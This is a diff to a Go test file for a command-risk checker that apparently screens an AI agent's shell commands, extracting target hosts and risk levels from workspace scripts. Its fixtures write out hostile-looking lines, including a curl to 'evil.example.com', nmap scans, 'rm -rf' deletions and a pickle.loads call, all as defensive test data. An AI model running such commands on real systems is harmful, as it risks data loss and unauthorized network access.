@@ -369,6 +369,12 @@ func TestRunnerShellArgsAndScopeHook(t *testing.T) {
 	if rec := post(r.ScopeToken(), `{"tool_name":"Bash","tool_input":{"command":"nmap 10.0.0.1"}}`); rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"decision":"deny"`) || !strings.Contains(rec.Body.String(), "10.0.0.1") {
 		t.Errorf("out-of-scope target = %d %s", rec.Code, rec.Body.String())
 	}
+	if err := os.WriteFile(filepath.Join(dataDir, chatWorkspacesDir, conv.ID, "x.sh"), []byte("dig internal.example\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if got := CommandTargets("bash x.sh", r.commandWorkspace(conv.ID, "")); !slices.Equal(got, []string{"internal.example"}) {
+		t.Errorf("targets of a workspace script = %v", got)
+	}
 }
 
 func TestRunnerWithoutShellAllowsOnlyArtexTools(t *testing.T) {
@@ -531,5 +537,72 @@ func TestRunnerShellProxy(t *testing.T) {
 	}
 	if strings.Contains(string(env), "HTTPS_PROXY=http://127.0.0.1:8788") {
 		t.Error("claude itself was routed through the recording proxy")
+	}
+}
+
+func TestExecutedScripts(t *testing.T) {
+	root, _ := filepath.EvalSymlinks(t.TempDir())
+	outside, _ := filepath.EvalSymlinks(t.TempDir())
+	write := func(path, body string) {
+		t.Helper()
+		if err := os.WriteFile(path, []byte(body), 0o700); err != nil {
+			t.Fatal(err)
+		}
+	}
+	write(filepath.Join(root, "x.sh"), "#!/bin/sh\n# docs: https://docs.example.net/howto\ncurl -s http://evil.example.com/a\nnmap internal.example\nrm -rf /tmp/work\n")
+	write(filepath.Join(root, "scan.py"), "import requests, pickle\nrequests.get('https://api.example.org/v1')\npickle.loads(b'')\n")
+	write(filepath.Join(root, "bin.elf"), "\x7fELF\x00http://elf.example.com/")
+	write(filepath.Join(outside, "y.sh"), "curl http://outside.example.com/\n")
+	if err := os.Symlink(filepath.Join(outside, "y.sh"), filepath.Join(root, "link.sh")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outside, filepath.Join(root, "linkdir")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Mkdir(filepath.Join(root, "sub"), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	ws := Workspace{Root: root, Cwd: root}
+	sh := []string{"evil.example.com", "internal.example"}
+	for _, c := range []struct {
+		cmd  string
+		ws   Workspace
+		want []string
+	}{
+		{"bash x.sh", ws, sh},
+		{"./x.sh", ws, sh},
+		{"chmod +x x.sh && sudo -E ./x.sh > out.log 2>&1", ws, sh},
+		{"sh -e -o pipefail x.sh", ws, sh},
+		{"source x.sh", ws, sh},
+		{"bash ../x.sh", Workspace{Root: root, Cwd: filepath.Join(root, "sub")}, sh},
+		{"bash " + filepath.Join(root, "x.sh"), ws, sh},
+		{"python3 -u scan.py", ws, []string{"api.example.org"}},
+		{"/usr/bin/python3.12 scan.py", ws, []string{"api.example.org"}},
+		{"python3 -m http.server", ws, nil},
+		{"bash -c 'echo hi' x.sh", ws, nil},
+		{"./bin.elf", ws, nil},
+		{"bash " + filepath.Join(outside, "y.sh"), ws, nil},
+		{"bash link.sh", ws, nil},
+		{"bash linkdir/y.sh", ws, nil},
+		{"bash x.sh", Workspace{}, nil},
+		{"cat x.sh", ws, nil},
+	} {
+		if got := CommandTargets(c.cmd, c.ws); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+
+	r := CommandRisk("bash x.sh", ws)
+	if r.Level != riskHigh || !slices.Contains(r.Reasons, "x.sh: "+shellRiskSignals[0].reason) {
+		t.Errorf("bash x.sh risk = %+v", r)
+	}
+	if r := CommandRisk("python3 scan.py", ws); r.Level != riskMedium || len(r.Reasons) != 1 || !strings.HasPrefix(r.Reasons[0], "scan.py: Python deserialization") {
+		t.Errorf("python3 scan.py risk = %+v", r)
+	}
+	if r := CommandRisk("bash x.sh", Workspace{}); r.Level != riskLow {
+		t.Errorf("without a workspace = %+v", r)
+	}
+	if r := CommandRisk("rm -rf build; bash link.sh", ws); r.Level != riskHigh || len(r.Reasons) != 1 {
+		t.Errorf("command risk kept = %+v", r)
 	}
 }
